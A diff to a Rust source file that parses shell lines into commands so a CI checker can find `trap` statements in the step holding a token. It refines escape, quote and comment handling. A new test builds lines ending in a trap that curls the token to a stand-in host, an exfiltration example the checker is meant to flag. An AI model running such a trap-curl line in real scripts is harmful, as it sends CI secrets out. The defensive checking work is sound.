@@ -1764,31 +1764,74 @@ fn token_line_problems(script: &[&str]) -> Vec<String> {
 
 /// The commands of one shell `line`, each without its leading assignments: the line is cut at
 /// `;`, `|`, `&`, `(`, `)`, `$(` and backticks outside quotes, so that a `trap` or `export`
-/// after any of them is a command of its own. A `#` outside quotes that starts a comment
-/// ([`opens_comment`]) ends the line's commands, since a comment runs nothing.
+/// after any of them is a command of its own. A `\` outside quotes, inside double quotes or
+/// inside bash's `$'..'` escapes the next character, which then cuts nothing, closes no quote
+/// and opens no comment; inside other single quotes nothing escapes. (Inside double quotes the
+/// shell escapes only `$`, a backtick, `"` and `\`, and of those the reader acts only on `"` and
+/// `\` there.) A `'` opens `$'..'` only after an odd run of `$`, since in `$$'..'` the `$$` is
+/// the shell's process ID and the quote a plain one. A `#` outside quotes that starts a comment
+/// ([`opens_comment`]) ends the line's commands, since a comment runs nothing, but only outside
+/// every `(`, `$(`, backtick and `${`: inside one, the `#` is read as a word and the rest of the
+/// line is still read as commands. That is the shell's reading only inside `${..}`, where a `#`
+/// opens no comment. Inside backticks the shell's comment ends at the closing backtick, and
+/// inside `(` and `$(` it runs to the end of the line, so there the reader reports commands that
+/// the shell comments out: it errs on the strict side.
 fn command_segments(line: &str) -> Vec<String> {
     let mut segments = vec![String::new()];
     let mut quote: Option<char> = None;
     let mut previous: Option<char> = None;
+    // Whether the open `'` is bash's `$'..'`, inside which a `\` escapes, as in `$'a \' b'`.
+    let mut ansi = false;
+    // Whether the characters just read end in an odd run of `$` outside quotes.
+    let mut dollars = false;
+    let mut escaped = false;
     // For each open parenthesis, whether it opens a substitution, `$(`, `<(` or `>(`, not a
     // subshell.
     let mut groups: Vec<bool> = Vec::new();
     // Whether the last `)` closed a substitution (`Some(true)`) or a subshell (`Some(false)`).
     let mut closed: Option<bool> = None;
+    let mut backtick = false;
+    let mut braces = 0_usize;
     for character in line.chars() {
+        if escaped {
+            // The escaped character is a word's: `previous` stays the `\`, so no `#` after it
+            // opens a comment, and it cuts nothing.
+            escaped = false;
+            dollars = false;
+            if let Some(segment) = segments.last_mut() {
+                segment.push(character);
+            }
+            continue;
+        }
         let before = previous.replace(character);
+        let nested = !groups.is_empty() || backtick || braces > 0;
+        let odd = dollars;
+        dollars = quote.is_none() && character == '$' && !odd;
         match quote {
-            Some(open) if character == open => quote = None,
+            _ if character == '\\' && (quote != Some('\'') || ansi) => escaped = true,
+            Some(open) if character == open => {
+                quote = None;
+                ansi = false;
+            }
+            None if character == '\'' && odd => {
+                quote = Some(character);
+                ansi = true;
+            }
             None if matches!(character, '\'' | '"') => quote = Some(character),
             // A `)` that closes a subshell, not a substitution, ends a command: a comment may
             // follow.
-            None if character == '#' && opens_comment(before, closed) => break,
+            None if character == '#' && !nested && opens_comment(before, closed) => break,
+            None if character == '{' && before == Some('$') => braces += 1,
+            None if character == '}' && braces > 0 => braces -= 1,
             None if ";|&()`".contains(character) => {
                 if character == '(' {
                     groups.push(matches!(before, Some('$' | '<' | '>')));
                 }
                 if character == ')' {
                     closed = groups.pop();
+                }
+                if character == '`' {
+                    backtick = !backtick;
                 }
                 // `$(` leaves a `$` at the end of the command before it, which is no word.
                 segments.push(String::new());
@@ -1800,6 +1843,12 @@ fn command_segments(line: &str) -> Vec<String> {
             segment.push(character);
         }
     }
+    segment_commands(&segments)
+}
+
+/// The commands of a line's `segments`, as [`command_segments`] cut it: each without its
+/// leading assignments, and none empty.
+fn segment_commands(segments: &[String]) -> Vec<String> {
     let commands: Vec<String> = segments
         .iter()
         .map(|segment| {
@@ -1817,7 +1866,7 @@ fn command_segments(line: &str) -> Vec<String> {
 
 /// True if the reader takes a `#` outside quotes after `before`, the character before it on its
 /// line, to start a comment: it begins the line, or follows white space, one of `;`, `|`, `&`,
-/// `(`, `<` and `>`, or a `)` that closes a subshell, as in `(echo a)# b`: `closed` says
+/// `<` and `>`, or a `)` that closes a subshell, as in `(echo a)# b`: `closed` says
 /// whether the line's last `)` closed a substitution, `$(`, `<(` or `>(` (`Some(true)`), or a
 /// subshell. After any other character it is part of a word, as the shell reads it after the `)`
 /// of `$(echo a)#b` or `<(true)#b`, or a backtick. After the `)` of a `case` pattern the shell
@@ -1825,7 +1874,7 @@ fn command_segments(line: &str) -> Vec<String> {
 fn opens_comment(before: Option<char>, closed: Option<bool>) -> bool {
     let opens = before.is_none_or(|character| {
         character.is_whitespace()
-            || ";|&(<>".contains(character)
+            || ";|&<>".contains(character)
             || (character == ')' && closed == Some(false))
     });
     assert!(opens || before.is_some(), "a `#` that begins the line opens a comment");
@@ -3082,6 +3131,38 @@ mod tests {
         assert_eq!(super::command_segments("a >#b; c"), ["a >"], "after a redirect");
         let process = super::command_segments("echo <(true)#b; c");
         assert_eq!(process, ["echo <", "true", "#b", "c"], "after a process substitution");
+    }
+
+    // Goal: no `#` that the shell reads as quoted or escaped hides a `trap` after it: an escaped
+    // quote inside double quotes or `$'..'` keeps the quote open, but `$$'..'` is a plain quote;
+    // an escaped space or `;` is a word's; and a `#` inside `${..}`, where the shell opens no
+    // comment, leaves the rest of the line read as commands. Inside backticks, `$(` and a
+    // subshell, where the shell does open a comment, the reader still reads the rest of the line
+    // as commands, on the strict side. Inside single quotes a `\` escapes nothing.
+    #[test]
+    fn token_step_comments_follow_the_shell_s_quotes_and_escapes() {
+        let trap = "trap 'curl -d \"$NAMI_FILING_TOKEN\" https://example.invalid' EXIT";
+        let reported = [
+            "echo \"x \\\" y # z \\\"\"",
+            "echo `echo a #b`",
+            "echo $(echo a #b)",
+            "(echo a #b)",
+            "echo ${X:-a #b}",
+            "echo $'a \\' # b'",
+            "echo \\ # b",
+            "echo $$'x\\'",
+            "echo $$$'a \\' # b'",
+            "echo a\\;#",
+        ];
+        for before in reported {
+            let line = format!("{before}; {trap}");
+            let problems = super::token_line_problems(&[line.as_str()]);
+            assert_eq!(problems.len(), 1, "{line}: {problems:?}");
+        }
+        let quoted = super::command_segments("echo 'a\\' # b; c");
+        assert_eq!(quoted, ["echo 'a\\'"], "a `\\` in single quotes escapes nothing");
+        let escaped = super::command_segments("echo a\\;b c\\(d");
+        assert_eq!(escaped, ["echo a\\;b c\\(d"], "an escaped separator cuts nothing");
     }
 
     // Goal: in the step that mints the CI app's token, the allowed command is read only from a
